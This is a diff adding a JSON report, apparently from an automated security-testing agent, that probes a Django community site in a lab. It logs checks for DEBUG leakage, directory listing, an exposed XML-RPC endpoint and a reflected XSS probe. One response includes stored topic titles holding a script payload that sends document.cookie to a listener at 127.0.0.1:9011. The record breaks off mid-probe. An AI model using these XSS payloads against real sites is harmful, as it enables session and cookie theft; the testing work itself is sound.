@@ -1,0 +1,454 @@
+{
+  "tool": "SecAgent-Unified",
+  "version": "0.1.0",
+  "generated_at": "2026-12-31T00:18:00+08:00",
+  "elapsed_seconds": 1967.18,
+  "target_commit": "unknown",
+  "mode": "unified",
+  "main": {
+    "tool": "SecAgent-main",
+    "version": "0.1.0",
+    "generated_at": "2026-12-30T23:53:15+08:00",
+    "elapsed_seconds": 481.83,
+    "target_commit": "unknown",
+    "mode": "main",
+    "phases": {
+      "ast": {
+        "elapsed": 0.31,
+        "findings": 31,
+        "stats": {
+          "files_scanned": 35,
+          "files_parsed": 34,
+          "files_failed": 1,
+          "template_findings": 14
+        }
+      },
+      "analyst": {
+        "role": "analyst",
+        "turns": 76,
+        "stop_reason": "finished",
+        "error": "",
+        "usage": {
+          "prompt_tokens": 5129633,
+          "completion_tokens": 68646,
+          "total_tokens": 5198279
+        },
+        "stats": {
+          "http_probe": 20,
+          "submit_finding": 23,
+          "finish": 1
+        },
+        "files_read": {
+          "app/admin/views.py": 481,
+          "lib/ylinux_xmlrpc.py": 252,
+          "app/account/views.py": 254,
+          "app/ydata/views.py": 149,
+          "app/ylab/views.py": 48,
+          "app/sessions/models.py": 71,
+          "app/account/urls.py": 17,
+          "settings.py": 177,
+          "urls.py": 64,
+          "app/ydata/urls.py": 10,
+          "app/ydata/models.py": 452,
+          "app/wiki/views.py": 467,
+          "app/wiki/utils.py": 36,
+          "app/ydata/util.py": 176,
+          "lib/markdown/__init__.py": 650,
+          "lib/markdown/postprocessors.py": 70,
+          "app/home/views.py": 81,
+          "app/account/models.py": 430,
+          "templates/wiki/topic.html": 69,
+          "app/ydata/forms.py": 128,
+          "app/ylab/urls.py": 9,
+          "lib/django_xmlrpc/views.py": 140,
+          "app/account/__init__.py": 100,
+          "app/admin/urls.py": 53,
+          "app/account/decorators.py": 82,
+          "app/account/middleware.py": 85,
+          "app/wiki/urls.py": 60,
+          "templates/wiki/post.html": 14,
+          "templates/wiki/replayAJAX.html": 31,
+          "templates/bbs/topic.html": 35,
+          "app/bbs/views.py": 90,
+          "app/sessions/middleware.py": 42,
+          "app/sessions/backends/db.py": 73,
+          "app/home/forms.py": 9,
+          "app/syndication/views.py": 209,
+          "app/me/views.py": 160
+        },
+        "probes": [
+          {
+            "method": "GET",
+            "path": "/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <meta name=\"google-site-verification\" content=\"2dFdZjchnNfxrEjgxT9Uj_oeqHOtAcEykLwQZ5HCbSY\" />\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/main.css\" />\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/home.css\" />\n    <title>首页 - YLinux.org</title>\n    <link rel=\"alternate\" type=\"application/rss+xml\" title=\"RSS 2.0\" href=\"/wiki/topic/news/\" />\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    <script type=\"text/javascript\" src=\"/ymedia/js/ylinux.js\" ></script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body>\n    <div id=\"container\">\n\n      <div id=\"header\">\n\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div class=\"right\">\n\n          <div id=\"tools\">\n            <form method=\"get\" action=\"http://www.google.com/search\" target=\"google_window\">\n              <input type=\"text\" name=\"as_q\" size=\"16\" maxlength=\"255\" value=\"\" id=\"s\"/>\n              <input type=\"image\" src=\"/ymedia/images/btn_search_box.gif\" width=\"27\" height=\"24\" id=\"go\" alt=\"Search\" title=\"Search\" />\n              <!--<input type=\"submit\" name=\"sa\" value=\"搜索\"/>-->\n              <input name=\"as_sitesearch\" value=\"ylinux.org\" type=\"hidden\"/>\n              <input name=\"newwindow\" value=\"1\" type=\"hidden\"/>\n              <input name=\"complete\" value=\"1\" type=\"hidden\"/>\n              <input name=\"forid\" value=\"zh-CN\" type=\"hidden\"/>\n              <input type=\"hidden\" name=\"num\" value=\"10\"/>\n              <input name=\"btnG\" value=\"Google+%E6%90%9C%E7%B4%A2&\" type=\"hidden\"/>\n              <input name=\"as_ft\" value=\"1\" type=\"hidden\"/>\n              <input name=\"as_qdr\" value=\"all\" type=\"hidden\"/>\n              <input name=\"as_occt\" value=\"any\" type=\"hidden\"/>\n              <input name=\"as_dt\" value=\"i\" type=\"hidden\"/>\n            </form>\n          </div>\n\n          <div id=\"account\">\n            \n            <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n            <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n            <span id=\"register\"><button type=\"button\">注册</button></span>\n            \n          </div>\n\n        </div>\n\n        <div id=\"navigator\">\n          <span>\n            <a href=\"/\" title=\"YLinux.org 的主页\">首页</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">新闻</a>\n            <a href=\"/me\" title=\"此部分还在开发中 ...\">ME</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">项目</a>\n            <a href=\"/wiki\" title=\"综合知识之库\">知识库</a>\n          </span>\n          <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        </div>\n\n      </div>\n      <!-- 结束 header -->\n\n\n\n      <!-- 开始 content -->\n      <div id=\"content\">\n      \n<script type=\"text/javascript\">\n\n    $(document).ready( function () {\n\n        // 显示更新信息\n        $(\"#show-update\").load(\"/wiki/show_update/ajax/\", function () {\n            $(this).addClass(\"list-catalog-done\");\n        });\n\n    });\n\n</script>\n\n<span class=\"welcome-newuser\">欢迎新用户：<a href=\"/account/16/\">claimed13</a></span>\n<div class=\"intro\">\n\n<p>\n  YLinux 社区研究中文计算机科学，不只是 GNU/Linux 。中文计算机科学应该是这样：“<span class=\"ylinux-goal\">任何以中文为母语的人，都能够使用中文和计算机进行交流</span>”。始学之，未存则建之。\n</p>\n\n</div>\n\n\n<div id=\"show-update\">\n</div>\n\n      </div>\n      <!-- 结束 content -->\n\n      <!-- 开始 footer -->\n      <div id=\"footer\">\n        版权 &copy <a href=\"http://ylinux.org\">YLinux.org</a> |\n        <a href=\"/about\">关于</a> |\n        <a href=\"/contact\">联系</a> |\n      </div>\n      <!-- 结束 footer -->\n      \n    </",
+            "note": "检查首页是否可访问及 DEBUG 状态"
+          },
+          {
+            "method": "GET",
+            "path": "/ymedia/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd\">\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"en\" lang=\"en\">\n  <head>\n    <meta http-equiv=\"Content-type\" content=\"text/html; charset=utf-8\" />\n    <meta http-equiv=\"Content-Language\" content=\"en-us\" />\n    <meta name=\"robots\" content=\"NONE,NOARCHIVE\" />\n    <title>Index of /</title>\n  </head>\n  <body>\n    <h1>Index of /</h1>\n    <ul>\n      \n      \n      <li><a href=\"robots.txt\">robots.txt</a></li>\n      \n      <li><a href=\"bbs/\">bbs/</a></li>\n      \n      <li><a href=\"themes/\">themes/</a></li>\n      \n      <li><a href=\"images/\">images/</a></li>\n      \n      <li><a href=\"js/\">js/</a></li>\n      \n      <li><a href=\"1g1gasset/\">1g1gasset/</a></li>\n      \n      <li><a href=\"ydata/\">ydata/</a></li>\n      \n    </ul>\n  </body>\n</html>\n",
+            "note": "检查静态目录列表是否泄露（settings.DEBUG + show_indexes）"
+          },
+          {
+            "method": "GET",
+            "path": "/nonexistent-page-xyz123/",
+            "status": 404,
+            "location": "",
+            "content_type": "text/html",
+            "body": "\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\" \"http://www.w3.org/TR/html4/loose.dtd\">\n<html lang=\"en\">\n<head>\n  <meta http-equiv=\"content-type\" content=\"text/html; charset=utf-8\">\n  <title>Page not found at /nonexistent-page-xyz123/</title>\n  <meta name=\"robots\" content=\"NONE,NOARCHIVE\">\n  <style type=\"text/css\">\n    html * { padding:0; margin:0; }\n    body * { padding:10px 20px; }\n    body * * { padding:0; }\n    body { font:small sans-serif; background:#eee; }\n    body>div { border-bottom:1px solid #ddd; }\n    h1 { font-weight:normal; margin-bottom:.4em; }\n    h1 span { font-size:60%; color:#666; font-weight:normal; }\n    table { border:none; border-collapse: collapse; width:100%; }\n    td, th { vertical-align:top; padding:2px 3px; }\n    th { width:12em; text-align:right; color:#666; padding-right:.5em; }\n    #info { background:#f6f6f6; }\n    #info ol { margin: 0.5em 4em; }\n    #info ol li { font-family: monospace; }\n    #summary { background: #ffc; }\n    #explanation { background:#eee; border-bottom: 0px none; }\n  </style>\n</head>\n<body>\n  <div id=\"summary\">\n    <h1>Page not found <span>(404)</span></h1>\n    <table class=\"meta\">\n      <tr>\n        <th>Request Method:</th>\n        <td>GET</td>\n      </tr>\n      <tr>\n        <th>Request URL:</th>\n      <td>http://192.168.229.128:8001/nonexistent-page-xyz123/</td>\n      </tr>\n    </table>\n  </div>\n  <div id=\"info\">\n    \n      <p>\n      Using the URLconf defined in <code>urls</code>,\n      Django tried these URL patterns, in this order:\n      </p>\n      <ol>\n        \n          <li>\n            \n                \n                \n            \n                ^$\n                [name='index']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^about/$\n                [name='about']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^contact/$\n                [name='contact']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^coding/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^sitemap.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^robots.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                ^admin/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^account/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^blog/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^bbs/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^ydata/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^lab/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^me/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^favicon\\.ico$\n                \n            \n          </li>\n        \n          <li>\n            \n                ^xmlrpc/$\n                [name='xmlrpc']\n            \n          </li>\n        \n          <li>\n            \n                ^ymedia/(?P&lt;path&gt;.*)$\n                \n            \n          </li>\n        \n      </ol>\n      <p>The current URL, <code>nonexistent-page-xyz123/</code>, didn't match any of these.</p>\n    \n  </div>\n\n  <div id=\"explanation\">\n    <p>\n      You're seeing this error because you have <code>DEBUG = True</code> in\n      your D",
+            "note": "检查 DEBUG=True 时 404 技术页是否泄露 URLconf 与配置"
+          },
+          {
+            "method": "GET",
+            "path": "/ymedia/ydata/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "\n<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Transitional//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-transitional.dtd\">\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"en\" lang=\"en\">\n  <head>\n    <meta http-equiv=\"Content-type\" content=\"text/html; charset=utf-8\" />\n    <meta http-equiv=\"Content-Language\" content=\"en-us\" />\n    <meta name=\"robots\" content=\"NONE,NOARCHIVE\" />\n    <title>Index of ydata/</title>\n  </head>\n  <body>\n    <h1>Index of ydata/</h1>\n    <ul>\n      \n      <li><a href=\"../\">../</a></li>\n      \n      \n      <li><a href=\"topics/\">topics/</a></li>\n      \n    </ul>\n  </body>\n</html>\n",
+            "note": "检查上传附件目录是否可列举"
+          },
+          {
+            "method": "GET",
+            "path": "/account/password/reset/%3Cscript%3Ealert(1)%3C/script%3E/",
+            "status": 403,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<h1>错误的 Key ： <script>alert(1)</script> </h1>",
+            "note": "验证 password_reset 视图中 key 未转义反射造成的 XSS"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/8/",
+            "status": 302,
+            "location": "http://192.168.229.128:8001/wiki/topic_not_exist/8/",
+            "content_type": "text/html; charset=utf-8",
+            "body": "",
+            "note": "观察 topic 页面如何渲染 topic.body_html（|safe）"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n          \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <title>[知识库] - YLinux.org</title>\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    \n\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/common.css\" />\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/wiki_index.css\" />\n\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/topic.css\" />\n    <script src=\"/ymedia/js/syntaxhighlighter/scripts/shCore.js\" type=\"text/javascript\"></script>\n    <script src=\"/ymedia/js/syntaxhighlighter/scripts/shAutoloader.js\" type=\"text/javascript\"></script>\n    <script type=\"text/javascript\" src=\"/ymedia/js/ylinux.js\" ></script>\n    <script type=\"text/javascript\" src=\"/ymedia/js/catalog.js\"></script>\n    <script type=\"text/javascript\">\n// depends on jQuery library\n// depends on ylinux.js\n\n$(document).ready( function () {\n    $(\"#cmenu ul\").slice(1).hide();\n    //$(\"#cmenu > ul:first-child ul\").hide();\n\n    $(\"#cmenu > li\").addClass(\"cmenu-li\");\n    $(\"#cmenu li:has(+ul)\").append(\"<span style='float:right'>&gt;</span>\");\n    $(\"#cmenu > ul\").addClass(\"cmenu-ul\");\n    $(\"#cmenu > ul > li\").addClass(\"cmenu-ul-li\");\n    $(\"#cmenu > ul > ul > li\").addClass(\"cmenu-ul-ul-li\");\n\n    $(\"#cmenu li\").click(function(event) {\n        //$(this).siblings('li').next('ul').slideUp();\n        $(this).siblings(\".cmenu-ul-expanded\").slideUp(\"100\");\n        $(this).next(\"ul\").slideDown(\"200\");\n        $(this).next(\"ul\").addClass(\"cmenu-ul-expanded\");\n    });\n    $(\"#cmenu .catalog-link a\").click(function (event) {\n        event.preventDefault();\n        ylinux_smooth_load(\"#view\", $(this).attr(\"href\")+\" #inner-view\", function() {\n            topic_item_init();\n            manage_init();\n            $(\"#cmenu\").fadeOut();\n            $(\"#view\").animate({\"margin-left\":\"0\"});\n        });\n        $(\".catalog-selected\").removeClass(\"catalog-selected\");\n        $(this).parent(\"li\").addClass(\"catalog-selected\");\n    });\n    function topic_title_clicked (event) {\n        event.preventDefault();\n        ylinux_smooth_load(\"#view\", $(this).attr(\"href\")+\" #topic\", function() {\n            topic_item_init();\n            $(\"#cmenu\").animate({\"width\":\"0\"});\n            $(\"#view\").animate({\"margin-left\":\"0\"});\n        });\n    }\n\n    //$(\"#manage\").css({\"background-color\":\"#aaa\", \"line-height\":\"34px\"});\n    //$(\"#nav-btn\").css({\"background-color\":\"#fff\",\"width\":\"2em\",\"line-height\":\"33px\"});\n    function manage_init() {\n        $(\"#nav-btn\").click(function (event) {\n            event.preventDefault();\n            //$(\"#cmenu\").slideToggle();\n            if($(\"#view\").css(\"margin-left\") != \"255px\") {\n                $(\"#cmenu\").fadeIn();\n                $(\"#view\").animate({\"margin-left\":\"255px\"});\n            } else {\n                $(\"#cmenu\").fadeOut();\n                $(\"#view\").animate({\"margin-left\":\"0\"});\n            }\n        });\n        $(\"#catalog-path a\").click(function(event) {\n            event.preventDefault();\n            ylinux_smooth_load(\"#view\", $(this).attr(\"href\") + \" #inner-view\", function() {\n                topic_item_init();\n                manage_init();\n                $(\".catalog-selected\").removeClass(\"catalog-selected\");\n            });\n        });\n    }\n    manage_init();\n\n    //$(\"#wiki-container-catalog\").css({\"position\":\"absolute\"});\n\n    // 定时刷新\n    set_wiki_update(\"1798645626\");\n});\n    </script>\n\n    <script type=\"text/javascript\">\n      $(document).ready(function () {\n        $(\".tools .s\").focus(function() {\n          $(this).attr('value', \"\");\n          $(this).css(\"color\", \"#000\");\n        }).blur(function() {\n          $(this).attr('value', \"搜索\");\n          $(this).css(\"color\", \"#ccc\");\n        });\n      });\n   ",
+            "note": "获取 wiki 首页以找到有效 topic id"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/ajax_show_update/",
+            "status": 404,
+            "location": "",
+            "content_type": "text/html",
+            "body": "\n<!DOCTYPE HTML PUBLIC \"-//W3C//DTD HTML 4.01 Transitional//EN\" \"http://www.w3.org/TR/html4/loose.dtd\">\n<html lang=\"en\">\n<head>\n  <meta http-equiv=\"content-type\" content=\"text/html; charset=utf-8\">\n  <title>Page not found at /wiki/ajax_show_update/</title>\n  <meta name=\"robots\" content=\"NONE,NOARCHIVE\">\n  <style type=\"text/css\">\n    html * { padding:0; margin:0; }\n    body * { padding:10px 20px; }\n    body * * { padding:0; }\n    body { font:small sans-serif; background:#eee; }\n    body>div { border-bottom:1px solid #ddd; }\n    h1 { font-weight:normal; margin-bottom:.4em; }\n    h1 span { font-size:60%; color:#666; font-weight:normal; }\n    table { border:none; border-collapse: collapse; width:100%; }\n    td, th { vertical-align:top; padding:2px 3px; }\n    th { width:12em; text-align:right; color:#666; padding-right:.5em; }\n    #info { background:#f6f6f6; }\n    #info ol { margin: 0.5em 4em; }\n    #info ol li { font-family: monospace; }\n    #summary { background: #ffc; }\n    #explanation { background:#eee; border-bottom: 0px none; }\n  </style>\n</head>\n<body>\n  <div id=\"summary\">\n    <h1>Page not found <span>(404)</span></h1>\n    <table class=\"meta\">\n      <tr>\n        <th>Request Method:</th>\n        <td>GET</td>\n      </tr>\n      <tr>\n        <th>Request URL:</th>\n      <td>http://192.168.229.128:8001/wiki/ajax_show_update/</td>\n      </tr>\n    </table>\n  </div>\n  <div id=\"info\">\n    \n      <p>\n      Using the URLconf defined in <code>urls</code>,\n      Django tried these URL patterns, in this order:\n      </p>\n      <ol>\n        \n          <li>\n            \n                \n                \n            \n                ^$\n                [name='index']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^about/$\n                [name='about']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^contact/$\n                [name='contact']\n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^coding/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^sitemap.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                \n                \n            \n                ^robots.txt/$\n                \n            \n          </li>\n        \n          <li>\n            \n                ^admin/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^account/\n                \n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^$\n                [name='index']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^catalog_not_exist/(?P&lt;id&gt;\\d+)/$\n                [name='catalog_not_exist']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^topic_not_exist/(?P&lt;id&gt;\\d+)/$\n                [name='topic_not_exist']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^post_not_exist/(?P&lt;id&gt;\\d+)/$\n                [name='post_not_exist']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^catalog/$\n                [name='catalogs']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n                \n            \n                ^catalog/(?P&lt;id&gt;\\d+)/$\n                [name='show_catalog']\n            \n          </li>\n        \n          <li>\n            \n                ^wiki/\n    ",
+            "note": "获取有效 topic id 与链接"
+          },
+          {
+            "method": "GET",
+            "path": "/xmlrpc/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\"\n\"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\">\n\n<html xmlns=\"http://www.w3.org/1999/xhtml\" xml:lang=\"zh\" lang=\"zh\">\n\n  <head>\n    <meta http-equiv=\"Content-Type\" content=\"text/html; charset=utf-8\"/>\n    <meta name=\"google-site-verification\" content=\"2dFdZjchnNfxrEjgxT9Uj_oeqHOtAcEykLwQZ5HCbSY\" />\n    <link REL=\"SHORTCUT ICON\" HREF=\"/ymedia/images/favicon.ico\">\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/main.css\" />\n    <link rel=\"stylesheet\" href=\"/ymedia/themes/default/home.css\" />\n    XML-RPC Service\n    <link rel=\"alternate\" type=\"application/rss+xml\" title=\"RSS 2.0\" href=\"/wiki/topic/news/\" />\n    <script type=\"text/javascript\" src=\"/ymedia/js/jquery-1.6.2.min.js\" ></script>\n    <script type=\"text/javascript\" src=\"/ymedia/js/ylinux.js\" ></script>\n  </head>\n\n  <!-- body 用 container 包容，分4块： header,navigator,content,footer -->  \n  <body>\n    <div id=\"container\">\n\n      <div id=\"header\">\n\n        <div id=\"logo\"><a href=\"/\"><img src=\"/ymedia/images/ylinux-logo.gif\" alt=\"YLinux\"/></a></div>\n        <div id=\"welcome\"><span>我们不只关注 GNU/Linux ！</span></div>\n\n        <div class=\"right\">\n\n          <div id=\"tools\">\n            <form method=\"get\" action=\"http://www.google.com/search\" target=\"google_window\">\n              <input type=\"text\" name=\"as_q\" size=\"16\" maxlength=\"255\" value=\"\" id=\"s\"/>\n              <input type=\"image\" src=\"/ymedia/images/btn_search_box.gif\" width=\"27\" height=\"24\" id=\"go\" alt=\"Search\" title=\"Search\" />\n              <!--<input type=\"submit\" name=\"sa\" value=\"搜索\"/>-->\n              <input name=\"as_sitesearch\" value=\"ylinux.org\" type=\"hidden\"/>\n              <input name=\"newwindow\" value=\"1\" type=\"hidden\"/>\n              <input name=\"complete\" value=\"1\" type=\"hidden\"/>\n              <input name=\"forid\" value=\"zh-CN\" type=\"hidden\"/>\n              <input type=\"hidden\" name=\"num\" value=\"10\"/>\n              <input name=\"btnG\" value=\"Google+%E6%90%9C%E7%B4%A2&\" type=\"hidden\"/>\n              <input name=\"as_ft\" value=\"1\" type=\"hidden\"/>\n              <input name=\"as_qdr\" value=\"all\" type=\"hidden\"/>\n              <input name=\"as_occt\" value=\"any\" type=\"hidden\"/>\n              <input name=\"as_dt\" value=\"i\" type=\"hidden\"/>\n            </form>\n          </div>\n\n          <div id=\"account\">\n            \n            <!--<a href=\"/account/login/\">登录</a> <a href=\"/account/register/\"><b>注册</b></a>-->\n            <span id=\"login\"><button type=\"button\" onclick=\"javascript: ajax_create_login()\">登录</button></span>\n            <span id=\"register\"><button type=\"button\">注册</button></span>\n            \n          </div>\n\n        </div>\n\n        <div id=\"navigator\">\n          <span>\n            <a href=\"/\" title=\"YLinux.org 的主页\">首页</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">新闻</a>\n            <a href=\"/me\" title=\"此部分还在开发中 ...\">ME</a>\n            <a href=\"/coding\" title=\"此部分还在开发中 ...\">项目</a>\n            <a href=\"/wiki\" title=\"综合知识之库\">知识库</a>\n          </span>\n          <a href=\"/wiki/topic/news/\"><img src=\"/ymedia/images/feed.gif\" alt=\"订阅最近动态\"/></a>\n        </div>\n\n      </div>\n      <!-- 结束 header -->\n\n\n\n      <!-- 开始 content -->\n      <div id=\"content\">\n      \n<h2>XML-RPC Service</h2>\n\n<p>You need to invoke this service using an XML-RPC Client.</p>\n\n<h3>The following methods are available :</h3>\n\n\n<div class=\"functions\">\n  <h4>delete_all_topic</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arguments :</strong> string, string\n    <br />\n    <strong>Type of return :</strong> string\n    <br />\n    <pre class=\"function_doc\">delete all topic</pre>\n  </div>\n</div>\n\n<div class=\"functions\">\n  <h4>delete_topic</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arguments :</strong> string, string, string\n    <br />\n    <strong>Type of return :</strong> string\n    <br />\n    <pre class=\"function_doc\">delete one topic</pre>\n  </div>\n</div>\n\n<div class=\"functions\">\n  <h4>metaWeblog.editPost</h4>\n  <div class=\"function_desc\">\n    <strong>Types of arg",
+            "note": "检查 XML-RPC 端点是否公开暴露方法列表"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/show_update/ajax/",
+            "status": 200,
+            "location": "",
+            "content_type": "text/html; charset=utf-8",
+            "body": "<div id=\"update-container\" class=\"clearfix\">\n\n  <div id=\"newest-topic-container\">\n    \n    <div class=\"newest-container-title\">\n      <h3>最新文章：</h3>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/20/\" target=\"_blank\">XSS07_Macro_Referencer</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:49</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/19/\" target=\"_blank\">&lt;script&gt;new Image().src=&#39;//127.0.0.1:9011/xss07?c=&#39;+encodeURIComponent(document.cookie)&lt;/script&gt;</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:49</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/18/\" target=\"_blank\">XSS06_Topic_Edit</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:48</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/17/\" target=\"_blank\">XSS05_Topic_Replay</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:48</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/16/\" target=\"_blank\">XSS03_Topic_Probe</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:48</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/15/\" target=\"_blank\">MacroTrigger</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:42</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/14/\" target=\"_blank\">&lt;script&gt;document.title=&#39;XMACRO&#39;&lt;/script&gt;</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:42</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/13/\" target=\"_blank\">XTopicBody</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/1/\" target=\"_blank\">admin</a></span>\n        <span class=\"time\">2026年12月30日 21:42</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/12/\" target=\"_blank\">XMLRPCInjectedTopic</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/5/\" target=\"_blank\">attacker</a></span>\n        <span class=\"time\">2026年12月30日 21:29</span>\n      </div>\n    </div>\n    \n    <div class=\"newtopic\">\n      <div class=\"newtopic-title\">\n        <span><a href=\"/wiki/topic/6/\" target=\"_blank\">HACKEDXMLRPCTITLE</a></span>\n      </div>\n      <div class=\"newtopic-info\">\n        <span class=\"user\"><a href=\"/account/4/\" target=\"_blank\">insider</a></span>\n        <span class=\"time\">2026年12月30日 21:29</span>\n      </div>\n    </div>\n    \n    \n  </div>\n\n\n  <div id=\"newest-post-container\">\n    \n    <div class=\"newest-container-title\">\n      <h3>最新回复：</h3>\n    </",
+            "note": "获取近期 topic 列表以拿到有效 topic id（用于确认 stored XSS 渲染点）"
+          },
+          {
+            "method": "GET",
+            "path": "/wiki/topic/20/",
+            "status": 200,
